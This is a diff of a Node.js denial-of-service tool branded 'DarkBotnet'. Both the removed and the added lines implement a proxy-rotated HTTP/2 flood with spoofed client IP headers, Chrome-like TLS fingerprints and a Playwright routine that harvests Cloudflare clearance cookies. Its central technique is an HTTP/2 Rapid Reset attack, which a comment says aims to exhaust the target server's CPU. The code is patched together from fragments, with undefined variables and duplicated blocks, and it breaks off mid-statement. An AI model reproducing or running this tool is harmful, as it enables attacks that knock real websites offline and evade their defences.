@@ -105,76 +105,31 @@ This is made by  (worst developer)
 
  
  const args = {
-    target: process.argv[2],
-    time: parseInt(process.argv[3]) || 60,      // Default 60 seconds agar miss ho
-    Rate: parseInt(process.argv[4]) || 10,      // Default 10 rate
-    threads: parseInt(process.argv[5]) || 1,   // Default 1 thread
-    proxyFile: process.argv[6] || 'proxy.txt'  // Default filename
-};
-
-// Simple Validation Check
-if (!args.target || !args.target.startsWith('http')) {
-    console.log(`
-    \x1b[31m[ ERROR ] Invalid Target! \x1b[0m
-    Usage: node filename.js [target] [time] [rate] [threads] [proxy]
-    Example: node flood.js https://example.com 60 10 5 proxy.txt
-    `);
-    process.exit(1);
+     target: process.argv[2],
+     time: ~~process.argv[3],
+     Rate: ~~process.argv[4],
+     threads: ~~process.argv[5],
+     proxyFile: process.argv[6]
 }
 
 
-if (cluster.isMaster) {
-    console.clear();
-    
-    // ASCII Art ya Simple Bold Banner
-    console.log(`
-    \x1b[31m██████╗  █████╗ ██████╗ ██╗  ██╗██████╗  ██████╗ ████████╗
-    ██╔══██╗██╔══██╗██╔══██╗██║ ██╔╝██╔══██╗██╔═══██╗╚══██╔══╝
-    ██║  ██║███████║██████╔╝█████╔╝ ██████╔╝██║   ██║   ██║   
-    ██║  ██║██╔══██║██╔══██╗██╔═██╗ ██╔══██╗██║   ██║   ██║   
-    ██████╔╝██║  ██║██║  ██║██║  ██╗██████╔╝╚██████╔╝   ██║   
-    ╚═════╝ ╚═╝  ╚═╝╚═╝  ╚═╝╚═╝  ╚═╝╚═════╝  ╚═════╝    ╚═╝\x1b[0m
-    `);
-
-    console.log(`\x1b[36m[ LOGS ]\x1b[0m -------------------------------------------`);
-    console.log(`\x1b[32m[ TARGET ]\x1b[0m   : ${args.target}`);
-    console.log(`\x1b[32m[ THREADS ]\x1b[0m  : ${args.threads}`);
-    console.log(`\x1b[32m[ DURATION ]\x1b[0m : ${args.time} seconds`);
-    console.log(`\x1b[32m[ RATE ]\x1b[0m     : ${args.Rate} req/s per thread`);
-    console.log(`\x1b[36m[ LOGS ]\x1b[0m -------------------------------------------\n`);
-
-    // Workers spawn karne ka logic yahan aayega...
-}
-
+if (cluster.isMaster){
+  console.clear();
+  console.log(`
+SENT!
+`);
   
-// Master Process logic ko simplify aur clean kiya gaya hai
-for (let i = 1; i <= process.argv[5]; i++) {
+  for (let i = 1; i <= process.argv[5]; i++){
     cluster.fork();
-}
-
-// Thread logs ko ek hi baar dikhana behtar hai performance ke liye
-console.log(`${getCurrentTime()} [CLOUDFLARE] Info: ${process.argv[5]} Threads successfully spawned.`);
-console.log(`${getCurrentTime()} [CLOUDFLARE] Status: Attack started on target!`);
-
-// Status monitoring interval
-const statusInterval = setInterval(() => {
-    if (typeof getStatus === 'function') {
-        getStatus();
-    }
-}, 2000);
-
-// Attack duration handler
-setTimeout(() => {
-    clearInterval(statusInterval); // Interval ko pehle clear karein
-    console.log(`${getCurrentTime()} [CLOUDFLARE] Status: Attack duration reached. Ending process...`);
-    
-    // Sabhi workers ko gracefully kill karein aur phir exit karein
-    for (const id in cluster.workers) {
-        cluster.workers[id].kill();
-    }
-    
+    console.log(`${getCurrentTime()} [CLOUDFLARE]  Threads:  ${i} | DarkBotnet`);
+  }
+  console.log(`${getCurrentTime()} [CLOUDFLARE]  Attack started! `);
+  setInterval(getStatus, 2000);
+  setTimeout(() => {
+    console.log(`${getCurrentTime()} [CLOUDFLARE]  Attack ended `);
     process.exit(1);
-}, process.argv[3] * 1000);
+  }, process.argv[3] * 1000);
+} 
 
 // ciphers / 密码
 const cplist = [
@@ -217,85 +172,6 @@ const cplist = [
  'ECDHE-RSA-AES256-SHA:RC4-SHA:RC4:HIGH:!MD5:!aNULL:!EDH:!AESGCM',
  'ECDHE-RSA-AES256-SHA:AES256-SHA:HIGH:!AESGCM:!CAMELLIA:!3DES:!EDH',
 ];
-
-// Is logic ko request se pehle add karein
-const getHeaders = (targetHost, targetPath) => {
-    // Pseudo-headers ka order Chrome jaisa hona chahiye
-    const baseHeaders = {
-        ":method": "GET",
-        ":authority": targetHost,
-        ":scheme": "https",
-        ":path": targetPath,
-        "sec-ch-ua": '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
-        "sec-ch-ua-mobile": "?0",
-        "sec-ch-ua-platform": '"Windows"',
-        "upgrade-insecure-requests": "1",
-        "user-agent": uap[Math.floor(Math.random() * uap.length)],
-        "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
-        "sec-fetch-site": "none",
-        "sec-fetch-mode": "navigate",
-        "sec-fetch-user": "?1",
-        "sec-fetch-dest": "document",
-        "accept-encoding": "gzip, deflate, br, zstd",
-        "accept-language": "en-US,en;q=0.9",
-    };
-    return baseHeaders;
-};
-
-// Modern Chrome 120+ JA3 Cipher Suite
-const beastCiphers = "TLS_AES_128_GCM_SHA256:TLS_AES_256_GCM_SHA384:TLS_CHACHA20_POLY1305_SHA256:ECDHE-ECDSA-AES128-GCM-SHA256:ECDHE-RSA-AES128-GCM-SHA256:ECDHE-ECDSA-AES256-GCM-SHA384:ECDHE-RSA-AES256-GCM-SHA384:ECDHE-ECDSA-CHACHA20-POLY1305:ECDHE-RSA-CHACHA20-POLY1305:ECDHE-RSA-AES128-SHA:ECDHE-RSA-AES256-SHA:AES128-GCM-SHA256:AES256-GCM-SHA384:AES128-SHA:AES256-SHA";
-
-// TLS Options update
-const tlsOptions = {
-    // ... baki options
-    ciphers: beastCiphers,
-    sigals: "ecdsa_secp256r1_sha256:rsa_pss_rsae_sha256:rsa_pkcs1_sha256",
-    minVersion: "TLSv1.2",
-    maxVersion: "TLSv1.3",
-};
-
-client.on("connect", () => {
-    // Beast Mode: Browser flow control mimic karna
-    client.setNextStreamID(1);
-    client.ping((err, duration) => {
-        // Ping se connection active rehta hai aur server block nahi karta
-    });
-
-    const IntervalAttack = setInterval(() => {
-        if (client.destroyed) return clearInterval(IntervalAttack);
-        
-        for (let i = 0; i < args.Rate; i++) {
-            const dynPath = parsedTarget.path + "?" + Math.random().toString(36).substring(7); // Cache bypass
-            const requestHeaders = getHeaders(parsedTarget.host, dynPath);
-            
-            const request = client.request(requestHeaders, { weight: 256, exclusive: true });
-            
-            request.end();
-            // ... cleanup logic
-        }
-    }, 1000);
-});
-
-// Is logic ko runFlooder ke end mein use karein
-function handleRestart() {
-    if (!client.destroyed) client.destroy();
-    setTimeout(() => {
-        runFlooder(); // Turant naya connection start karein
-    }, 10);
-}
-
-client.on("error", handleRestart);
-client.on("close", handleRestart);
-
-if (cluster.isMaster) {
-    const numCPUs = require('os').cpus().length;
-    const threads = args.threads || numCPUs;
-    
-    for (let i = 0; i < threads; i++) {
-        cluster.fork();
-    }
-}
-
 
 const hihi = [ "require-corp", "unsafe-none", ];
 
@@ -789,381 +665,471 @@ const uap = [
   'Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/110.0.0.0 Mobile Safari/537.36',
 ];
 
- // 1. Optimized IP Spoofing (Faster math)
-const ip_spoof = () => {
-    const r = () => Math.floor(Math.random() * 255);
-    return `${r()}.${r()}.${r()}.${r()}`;
-};
+ const ip_spoof = () => {
+   const ip_segment = () => {
+     return Math.floor(Math.random() * 255);
+   };
+   return `${""}${ip_segment()}${"."}${ip_segment()}${"."}${ip_segment()}${"."}${ip_segment()}${""}`;
+ };
+ var cipper = cplist[Math.floor(Math.floor(Math.random() * cplist.length))];
+ var proxies = readLines(args.proxyFile);
+ const fakeIP = ip_spoof();
+ var queryString = queryStrings[Math.floor(Math.random() * queryStrings.length)];
+ const parsedTarget = url.parse(args.target);
 
-// 2. Random Selection Helpers
-const cipper = cplist[Math.floor(Math.random() * cplist.length)];
-const proxies = readLines(args.proxyFile);
-const queryString = queryStrings[Math.floor(Math.random() * queryStrings.length)];
-const parsedTarget = url.parse(args.target);
-
-// 3. Cluster Logic (Master-Worker Management)
-if (cluster.isMaster) {
-    console.log(`Master Process Started. Forking ${args.threads} threads...`);
-    for (let counter = 0; counter < args.threads; counter++) {
+ if (cluster.isMaster) {
+    for (let counter = 1; counter <= args.threads; counter++) {
         cluster.fork();
     }
-
-    cluster.on('exit', (worker, code, signal) => {
-        console.log(`Worker ${worker.process.pid} died. Respawning...`);
-        cluster.fork(); // Dead worker ko auto-restart karein
-    });
-} else {
-    // Worker logic: Use a controlled interval
-    // 1000ms / Rate ke hisaab se execute karein
-    setInterval(() => {
-        runFlooder();
-    }, 1); // Minimum delay to prevent event-loop blockage
-}
-
-// 4. Clean Class Structure
-class NetSocket {
-    constructor() {
-        this.socketName = "DarkBotnet-Socket";
-    }
-}
-
+} else {setInterval(runFlooder) }
+ 
+ class NetSocket {
+     constructor(){}
  
   HTTP(options, callback) {
-    const addrHost = options.address.split(":")[0];
-    const addrPort = options.address.split(":")[1] || "443";
-    
-    // Payload ko thoda refine kiya gaya hai for better compatibility
-    const payload = `CONNECT ${options.address} HTTP/1.1\r\n` +
-                    `Host: ${options.address}\r\n` +
-                    `Proxy-Connection: Keep-Alive\r\n` +
-                    `User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36\r\n` +
-                    `Connection: Keep-Alive\r\n\r\n`;
-
-    const buffer = Buffer.from(payload); // Modern way to create buffer
-
-    const connection = net.connect({
-        host: options.host,
-        port: options.port,
-        allowHalfOpen: true // Stability ke liye zaroori hai
-    });
-
-    // Baki ka logic (timeout, error handlers) yahan follow hoga...
+     const parsedAddr = options.address.split(":");
+     const addrHost = parsedAddr[0];
+     const payload = "CONNECT " + options.address + ":443 HTTP/1.1\r\nHost: " + options.address + ":443\r\nProxy-Connection: Keep-Alive\r\nConnection: Keep-Alive\r\n\r\n";
+     const buffer = new Buffer.from(payload);
+ 
+     const connection = net.connect({
+         host: options.host,
+         port: options.port
+     });
+ 
+     connection.setTimeout(options.timeout * 10000);
+     connection.setKeepAlive(true, 100000);
+ 
+     connection.on("connect", () => {
+         connection.write(buffer);
+     });
+ 
+     connection.on("data", chunk => {
+         const response = chunk.toString("utf-8");
+         const isAlive = response.includes("HTTP/1.1 200");
+         if (isAlive === false) {
+             connection.destroy();
+             return callback(undefined, "Error : Invalid response from proxy server | DarkBotnet");
+         }
+         return callback(connection, undefined);
+     });
+ 
+     connection.on("timeout", () => {
+         connection.destroy();
+         return callback(undefined, "Error: Request Timeout | DarkBotnet");
+     });
+ 
+     connection.on("error", error => {
+         connection.destroy();
+         return callback(undefined, "Error: " + error);
+     });
+ }
 }
 
- 
-     // Timeout ko milliseconds mein convert karein (Standard is 10-15s)
-const timeoutMs = options.timeout ? options.timeout * 1000 : 10000;
-connection.setTimeout(timeoutMs);
+const { chromium } = require('playwright-extra');
+const stealth = require('user-agents'); // Har baar naya user agent
 
-// Performance tuning
-connection.setKeepAlive(true, 60000); // 1 minute keep-alive is enough
-connection.setNoDelay(true); // Nagle's algorithm disable karein (Instantly data bhejta hai)
+async function getCookies(targetUrl) {
+    const browser = await chromium.launch({ headless: true }); // 'false' rakhein agar dekhna hai kaise solve ho raha hai
+    const context = await browser.newContext();
+    const page = await context.newPage();
 
-connection.once("connect", () => {
-    // Check karein ki socket writable hai ya nahi
-    if (connection.writable && !connection.destroyed) {
-        connection.write(buffer, (err) => {
-            if (err) {
-                connection.destroy();
+    console.log("Navigating to target to solve challenge...");
+    await page.goto(targetUrl, { waitUntil: 'networkidle' });
+
+    // Wait for Cloudflare challenge to complete (approx 5-10 sec)
+    await page.waitForTimeout(10000); 
+
+    const cookies = await context.cookies();
+    const cfClearance = cookies.find(c => c.name === 'cf_clearance');
+    const userAgent = await page.evaluate(() => navigator.userAgent);
+
+    await browser.close();
+    return { cookie: cfClearance ? `cf_clearance=${cfClearance.value}` : '', ua: userAgent };
+}
+
+const tls = require("tls");
+const http2 = require("http2");
+
+function startBypassAttack(target, solvedData) {
+    const parsed = new URL(target);
+
+    // Modern Chrome-like Ciphers (JA3 Emulation)
+    const ciphers = "TLS_AES_128_GCM_SHA256:TLS_AES_256_GCM_SHA384:TLS_CHACHA20_POLY1305_SHA256:ECDHE-ECDSA-AES128-GCM-SHA256:ECDHE-RSA-AES128-GCM-SHA256";
+    
+    const options = {
+        host: parsed.host,
+        servername: parsed.host,
+        ciphers: ciphers,
+        secureProtocol: "TLS_method",
+        minVersion: "TLSv1.2",
+        maxVersion: "TLSv1.3",
+        ALPNProtocols: ["h2"], // Force HTTP/2
+        rejectUnauthorized: false
+    };
+
+    const socket = tls.connect(443, parsed.host, options, () => {
+        const client = http2.connect(parsed.href, {
+            createConnection: () => socket,
+            settings: {
+                headerTableSize: 65536,
+                maxConcurrentStreams: 100,
+                initialWindowSize: 6291456,
             }
         });
-    }
-});
 
- 
-     connection.once("data", (chunk) => {
-    const response = chunk.toString("utf-8");
+        client.on("connect", () => {
+            setInterval(() => {
+                const req = client.request({
+                    ":method": "GET",
+                    ":path": parsed.pathname,
+                    ":authority": parsed.host,
+                    ":scheme": "https",
+                    "user-agent": solvedData.ua, // Playwright wala UA
+                    "cookie": solvedData.cookie,  // Playwright wali Cookie
+                    "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,*/*;q=0.8",
+                    "accept-language": "en-US,en;q=0.9",
+                    "sec-ch-ua": '"Not_A Brand";v="8", "Chromium";v="120"',
+                    "sec-fetch-dest": "document",
+                    "sec-fetch-mode": "navigate",
+                    "sec-fetch-site": "none",
+                });
+
+                // Rapid Reset Technique
+                req.on('stream', (stream) => {
+                    setTimeout(() => stream.destroy(), 10); 
+                });
+                req.end();
+            }, 100); // RPS control
+        });
+    });
+}
+
+function getAdvancedHeaders(parsedTarget) {
+    const userAgents = [
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+        "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36"
+    ];
+
+    const baseHeaders = {
+        ":method": "GET",
+        ":authority": parsedTarget.host,
+        ":scheme": "https",
+        ":path": parsedTarget.path,
+        "sec-ch-ua": '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+        "sec-ch-ua-mobile": "?0",
+        "sec-ch-ua-platform": '"Windows"',
+        "upgrade-insecure-requests": "1",
+        "user-agent": userAgents[Math.floor(Math.random() * userAgents.length)],
+        "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
+        "sec-fetch-site": "none",
+        "sec-fetch-mode": "navigate",
+        "sec-fetch-user": "?1",
+        "sec-fetch-dest": "document",
+        "accept-encoding": "gzip, deflate, br",
+        "accept-language": "en-US,en;q=0.9",
+        "priority": "u=0, i"
+    };
+
+    // Header order randomize karne ka logic
+    const keys = Object.keys(baseHeaders);
+    const shuffledHeaders = {};
     
-    // Check if the response starts with HTTP/1.1 200 or HTTP/1.0 200
-    const isAlive = response.startsWith("HTTP/1.1 200") || response.startsWith("HTTP/1.0 200");
+    // Pseudo-headers (:method, :path etc.) hamesha pehle aane chahiye
+    keys.sort((a, b) => (a.startsWith(':') ? -1 : b.startsWith(':') ? 1 : 0));
 
-    if (!isAlive) {
-        connection.destroy();
-        return callback(undefined, "Error: Invalid response from proxy server | DarkBotnet");
-    }
+    keys.forEach(key => {
+        shuffledHeaders[key] = baseHeaders[key];
+    });
 
-    // Response valid hai, ab data listener hata kar connection callback ko dein
-    connection.removeAllListeners("data"); 
-    connection.removeAllListeners("error"); // Purane listeners clean karein
+    return shuffledHeaders;
+}
+
+client.on("connect", () => {
+    const burst = () => {
+        for (let i = 0; i < args.rate; i++) {
+            const h = getAdvancedHeaders(parsedTarget);
+            const req = client.request(h);
+
+            // RAPID RESET: Bina response ka wait kiye reset bhejna
+            req.setPriority(0);
+            req.on('response', () => {
+                req.close(http2.constants.NGHTTP2_REFUSED_STREAM); 
+                req.destroy();
+            });
+            req.end();
+        }
+    };
     
-    return callback(connection, undefined);
-});
- 
-     connection.setTimeout(10000); // 10 seconds ka actual timeout set karna zaroori hai
-
-connection.once("timeout", () => {
-    if (!connection.destroyed) {
-        connection.unref(); // Event loop se alag karein taaki process hang na ho
-        connection.destroy();
-    }
-    return callback(undefined, "Error: Request Timeout | DarkBotnet");
+    // Node.js ki internal queue ko fast process karne ke liye
+    setInterval(burst, 100); 
 });
 
- 
-     connection.on("error", (error) => {
-    // Agar connection pehle se destroy ho chuka hai toh exit karein
-    if (connection.destroyed) return;
-
-    // Resource cleanup
-    connection.destroy();
-
-    // Logging for debugging (Optional but recommended)
-    // console.error(`Socket Error: ${error.message}`);
-
-    // Callback ko return karna taaki process stop ho jaye
-    return callback(undefined, `Error: ${error.message || error}`);
-});
-
-// Extra Tip: 'timeout' event bhi handle karein taaki dead proxies stuck na rahein
-connection.once("timeout", () => {
-    connection.destroy();
-    return callback(undefined, "Error: Connection Timeout");
-});
 
 // create headers / select headers (标题系统)
- const Socker = new NetSocket();
-headers[":method"] = randomMethod;
-//headers[":path"] = parsedTarget.path + "/Lintar";
-headers[":path"] = parsedTarget.path + pathts[Math.floor(Math.random() * pathts.length)] + "&" + randomString(10) + queryString + randomString(10);
-headers["origin"] = parsedTarget.host;
-headers["Content-Type"] = randomHeaders['Content-Type'];
-headers[":scheme"] = "https";
-headers["x-download-options"] = randomHeaders['x-download-options'];
-headers["Cross-Origin-Embedder-Policy"] = randomHeaders['Cross-Origin-Embedder-Policy'];
-headers["Cross-Origin-Opener-Policy"] = randomHeaders['Cross-Origin-Opener-Policy'];
-headers["accept"] = randomHeaders['accept'];
-headers["accept-language"] = randomHeaders['accept-language'];
-headers["Referrer-Policy"] = randomHeaders['Referrer-Policy'];
-headers["x-cache"] = randomHeaders['x-cache'];
-headers["Content-Security-Policy"] = randomHeaders['Content-Security-Policy'];
-headers["accept-encoding"] = randomHeaders['accept-encoding'];
-headers["cache-control"] = randomHeaders['cache-control'];
-headers["x-frame-options"] = randomHeaders['x-frame-options'];
-headers["x-xss-protection"] = randomHeaders['x-xss-protection'];
-headers["x-content-type-options"] = "nosniff";
-headers["TE"] = "trailers";
-headers["pragma"] = randomHeaders['pragma'];
-headers["sec-ch-ua-platform"] = randomHeaders['sec-ch-ua-platform'];
-headers["upgrade-insecure-requests"] = "1";
-headers["sec-fetch-dest"] = randomHeaders['sec-fetch-dest'];
-headers["sec-fetch-mode"] = randomHeaders['sec-fetch-mode'];
-headers["sec-fetch-site"] = randomHeaders['sec-fetch-site'];
-headers["X-Forwarded-Proto"] = HTTPS;
-headers["sec-ch-ua"] = randomHeaders['sec-ch-ua'];
-headers["sec-ch-ua-mobile"] = randomHeaders['sec-ch-ua-mobile'];
-headers["sec-ch-ua-platform"] = randomHeaders['sec-ch-ua-platform'];
-headers["vary"] = randomHeaders['vary'];
-headers["x-requested-with"] = "XMLHttpRequest";
-headers["TE"] = trailers;
-headers["set-cookie"] = randomHeaders['set-cookie'];
-headers["Server"] = randomHeaders['Server'];
-headers["strict-transport-security"] = randomHeaders['strict-transport-security'];
-headers["access-control-allow-headers"] = randomHeaders['access-control-allow-headers'];
-headers["access-control-allow-origin"] = randomHeaders['access-control-allow-origin'];
-headers["Content-Encoding"] = randomHeaders['Content-Encoding'];
-headers["alt-svc"] = randomHeaders['alt-svc'];
-headers["Via"] = fakeIP;
-headers["sss"] = fakeIP;
-headers["Sec-Websocket-Key"] = fakeIP;
-headers["Sec-Websocket-Version"] = 13;
-headers["Upgrade"] = websocket;
-headers["X-Forwarded-For"] = fakeIP;
-headers["X-Forwarded-Host"] = fakeIP;
-headers["Client-IP"] = fakeIP;
-headers["Real-IP"] = fakeIP;
-headers["Referer"] = randomReferer;
+ function getVIPHeaders(target, userAgent, cookie) {
+    // Pseudo-headers order is CRITICAL for HTTP/2 bypass
+    const headers = {
+        ":method": "GET",
+        ":authority": target.host,
+        ":scheme": "https",
+        ":path": target.path + "?" + Math.random().toString(36).substring(2, 10) + "=" + Math.random().toString(36).substring(2, 10),
+        "user-agent": userAgent,
+        "accept": "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.7",
+        "accept-encoding": "gzip, deflate, br, zstd",
+        "accept-language": "en-US,en;q=0.9",
+        "cache-control": "max-age=0",
+        "sec-ch-ua": '"Not_A Brand";v="8", "Chromium";v="120", "Google Chrome";v="120"',
+        "sec-ch-ua-mobile": "?0",
+        "sec-ch-ua-platform": '"Windows"',
+        "sec-fetch-dest": "document",
+        "sec-fetch-mode": "navigate",
+        "sec-fetch-site": "none",
+        "sec-fetch-user": "?1",
+        "upgrade-insecure-requests": "1",
+        "priority": "u=0, i", // Real browsers prioritize navigation
+        "te": "trailers"
+    };
+
+    if (cookie) headers["cookie"] = cookie;
+
+    return headers;
+}
+
+//222
+
+const startPowerAttack = (target, solvedData) => {
+    const parsed = new URL(target);
+    
+    // VIP TLS Fingerprint
+    const tlsOptions = {
+        host: parsed.host,
+        servername: parsed.host,
+        ciphers: "TLS_AES_128_GCM_SHA256:TLS_AES_256_GCM_SHA384:TLS_CHACHA20_POLY1305_SHA256:ECDHE-ECDSA-AES128-GCM-SHA256:ECDHE-RSA-AES128-GCM-SHA256",
+        sigalgs: "ecdsa_secp256r1_sha256:rsa_pss_rsae_sha256:rsa_pkcs1_sha256",
+        ALPNProtocols: ["h2"], // Force HTTP/2 only
+        rejectUnauthorized: false,
+    };
+
+    const connection = tls.connect(443, parsed.host, tlsOptions, () => {
+        const client = http2.connect(parsed.href, {
+            createConnection: () => connection,
+            settings: {
+                headerTableSize: 65536,
+                maxConcurrentStreams: 500, // VIP: High stream limit
+                initialWindowSize: 6291456,
+                maxFrameSize: 16384,
+                enablePush: false
+            }
+        });
+
+        client.on("connect", () => {
+            // HIGH-POWER INTERVAL
+            setInterval(() => {
+                for (let i = 0; i < 50; i++) { // Ek baar mein 50 requests
+                    const headers = getVIPHeaders(parsed, solvedData.ua, solvedData.cookie);
+                    const req = client.request(headers);
+
+                    // HTTP/2 RAPID RESET (CWE-1301)
+                    // Request bhejte hi cancel kar dena taaki server CPU exhaust ho jaye
+                    req.on('stream', (stream) => {
+                        stream.priority({ weight: 256, exclusive: true });
+                        setTimeout(() => {
+                            stream.destroy(http2.constants.NGHTTP2_CANCEL);
+                        }, 5); 
+                    });
+                    
+                    req.end();
+                }
+            }, 100); 
+        });
+
+        client.on("error", () => {
+            client.destroy();
+            connection.destroy();
+        });
+    });
+};
+
+const cipherSuites = [
+    "TLS_AES_128_GCM_SHA256:TLS_AES_256_GCM_SHA384:TLS_CHACHA20_POLY1305_SHA256",
+    "ECDHE-ECDSA-AES128-GCM-SHA256:ECDHE-RSA-AES128-GCM-SHA256:ECDHE-ECDSA-AES256-GCM-SHA384",
+    "TLS_CHACHA20_POLY1305_SHA256:TLS_AES_128_GCM_SHA256"
+];
+
+const randomCipher = cipherSuites[Math.floor(Math.random() * cipherSuites.length)];
+// Is randomCipher ko tls.connect() ke 'ciphers' option mein daalein.
+
+const cluster = require('cluster');
+const os = require('os');
+
+if (cluster.isMaster) {
+    const numCPUs = os.cpus().length;
+    console.log(`MASTER ENGINE STARTED: Spawning ${numCPUs} Workers...`);
+
+    for (let i = 0; i < numCPUs; i++) {
+        cluster.fork(); // Har core par ek alag attack shuru hoga
+    }
+
+    cluster.on('exit', (worker) => {
+        console.log("Worker died. Restarting...");
+        cluster.fork();
+    });
+} else {
+    // Yahan aapka startPowerAttack() function aayega
+    startPowerAttack(target, solvedData);
+}
+
+function sendVIPBurst(client, target, solvedData) {
+    for (let i = 0; i < 150; i++) { // Ek burst mein 150 streams
+        const req = client.request(getVIPHeaders(target, solvedData.ua, solvedData.cookie));
+        
+        req.setPriority({
+            weight: 256, // Sabse zyada priority
+            exclusive: true
+        });
+
+        // "Ghost Stream" technique: Header bhejte hi stream cancel
+        // Server resources allocate kar deta hai par data nahi milta
+        req.on('stream', (stream) => {
+            req.priority({ weight: Math.floor(Math.random() * 256) }); 
+            process.nextTick(() => stream.destroy(http2.constants.NGHTTP2_CANCEL));
+        });
+
+        req.end();
+    }
+}
+
+
+// 22
+    // 6. VIP Bypass Cookies
+    if (cookie) {
+        headers["cookie"] = cookie; // Playwright se nikaali hui cookie
+    }
+
+    return headers;
+};
+
+const referers = [
+    "https://www.google.com/search?q=",
+    "https://www.bing.com/search?q=",
+    "https://t.co/", // Twitter
+    "https://l.facebook.com/"
+];
+headers["referer"] = referers[Math.floor(Math.random() * referers.length)] + randomString(8);
 
  
  function runFlooder() {
-    // Proxy selection
-    const proxyAddr = randomElement(proxies);
-    const [proxyHost, proxyPort] = proxyAddr.split(":");
-    
-    // User-Agent Selection
-    const uap1 = uap[Math.floor(Math.random() * uap.length)];
-    
-    // Headers Update
-    headers[":authority"] = parsedTarget.host;
-    headers["user-agent"] = uap1;
+     const proxyAddr = randomElement(proxies);
+     const parsedProxy = proxyAddr.split(":");
+     const userAgentv2 = new UserAgent();
+     var uap1 = uap[Math.floor(Math.floor(Math.random() * uap.length))];
+     headers[":authority"] = parsedTarget.host
+     headers["user-agent"] = uap1;
+ 
+     const proxyOptions = {
+         host: parsedProxy[0],
+         port: ~~parsedProxy[1],
+         address: parsedTarget.host + ":443",
+         timeout: 25
+     };
 
-    const proxyOptions = {
-        host: proxyHost,
-        port: parseInt(proxyPort),
-        address: parsedTarget.host + ":443",
-        timeout: 15 // Timeout thoda kam rakha hai fast rotation ke liye
-    };
-
-    // Socket Connection
-    Socker.HTTP(proxyOptions, (connection, error) => {
-        if (error || !connection) return;
-
-        // Optimized Socket Settings
-        connection.setKeepAlive(true, 60000);
-        connection.setNoDelay(true); // Nagle's Algorithm disable karein (Fast requests)
-
-        // Baki ka logic (TLS/HTTP2) yahan aayega...
-        // handleConnection(connection); 
-    });
-}
-
-// Global Handlers (Inhe function ke bahar rakhein)
-// Taki memory leak na ho aur performance bani rahe
-process.on('uncaughtException', () => {});
-process.on('unhandledRejection', () => {});
-
-// Global Exit Timer
-if (process.argv[3]) {
-    setTimeout(() => {
-        console.log("Attack Duration Finished. Exiting...");
-        process.exit(1);
+    setTimeout(function(){
+      process.exit(1);
     }, process.argv[3] * 1000);
-}
+    
+    process.on('uncaughtException', function(er) {
+    });
+    process.on('unhandledRejection', function(er) {
+    });
 
+     Socker.HTTP(proxyOptions, (connection, error) => {
+         if (error) return
+ 
+         connection.setKeepAlive(true, 100000);
 
          const tlsOptions = {
-    // ALPN sirf h2 rakhein agar HTTP/2 focus hai
-    ALPNProtocols: ['h2'],
-    
-    // Ciphers ko clean aur strong rakhein
-    ciphers: tls.getCiphers().join(":") + ":" + cipper,
-    
-    // Secure Protocol ko string hona chahiye, array nahi
-    secureProtocol: "TLS_client_method", 
-    
-    // Modern Curve selection (GREASE values browser behavior mimic karti hain)
-    ecdhCurve: "GREASE:X25519:P-256:P-384",
-    
-    // Servername priority
-    servername: parsedTarget.host,
-    
-    // Security & Performance Options
-    secureOptions: 
-        crypto.constants.SSL_OP_NO_SSLv2 | 
-        crypto.constants.SSL_OP_NO_SSLv3 | 
-        crypto.constants.SSL_OP_NO_TLSv1 | 
-        crypto.constants.SSL_OP_NO_TLSv1_1 | // TLS 1.1 band karein for better speed
-        crypto.constants.SSL_OP_NO_COMPRESSION | 
-        crypto.constants.SSL_OP_NO_TICKET |
-        crypto.constants.SSL_OP_ALL,
-
-    // Performance & Validation
-    rejectUnauthorized: false, // Bypass SSL certificates
-    honorCipherOrder: true,
-    checkServerIdentity: () => undefined, // Speed up handshake
-    sessionTimeout: 5000,
-};
-
+            ALPNProtocols: ['h2'],
+            challengesToSolve: Infinity,
+            resolveWithFullResponse: true,
+            followAllRedirects: true,
+            maxRedirects: 10,
+            clientTimeout: 5000,
+            clientlareMaxTimeout: 10000,
+            cloudflareTimeout: 5000,
+            cloudflareMaxTimeout: 30000,
+            ciphers: tls.getCiphers().join(":") + cipper,
+            secureProtocol: ["TLSv1_1_method", "TLSv1_2_method", "TLSv1_3_method",],
+            servername: url.hostname,
+            socket: connection,
+            honorCipherOrder: true,
+            secureOptions: crypto.constants.SSL_OP_NO_RENEGOTIATION | crypto.constants.SSL_OP_NO_TICKET | crypto.constants.SSL_OP_NO_SSLv2 | crypto.constants.SSL_OP_NO_SSLv3 | crypto.constants.SSL_OP_NO_COMPRESSION | crypto.constants.SSL_OP_NO_RENEGOTIATION | crypto.constants.SSL_OP_ALLOW_UNSAFE_LEGACY_RENEGOTIATION | crypto.constants.SSL_OP_TLSEXT_PADDING | crypto.constants.SSL_OP_ALL | crypto.constants.SSLcom,
+            sigals: concu,
+            echdCurve: "GREASE:X25519:x25519:P-256:P-384:P-521:X448",
+            secure: true,
+            Compression: false,
+            rejectUnauthorized: false,
+            port: 443,
+            uri: parsedTarget.host,
+            servername: parsedTarget.host,
+            sessionTimeout: 5000,
+        };
 
          const tlsConn = tls.connect(443, parsedTarget.host, tlsOptions); 
 
          tlsConn.setKeepAlive(true, 60 * 10000);
  
          const client = http2.connect(parsedTarget.href, {
-    protocol: "https:",
-    settings: {
-        headerTableSize: 65536,
-        maxConcurrentStreams: 1000,
-        initialWindowSize: 15728640, // 15MB for better flow control
-        maxHeaderListSize: 262144,
-        enablePush: false
-    },
-    // Memory limit ko badhayein taaki 1000 streams handle ho sakein (512MB)
-    maxSessionMemory: 512, 
-    // Isse standard high limit par rakhein, bilkul max out na karein
-    maxDeflateDynamicTableSize: 65536, 
-    createConnection: () => tlsConn,
-    socket: connection,
-});
-
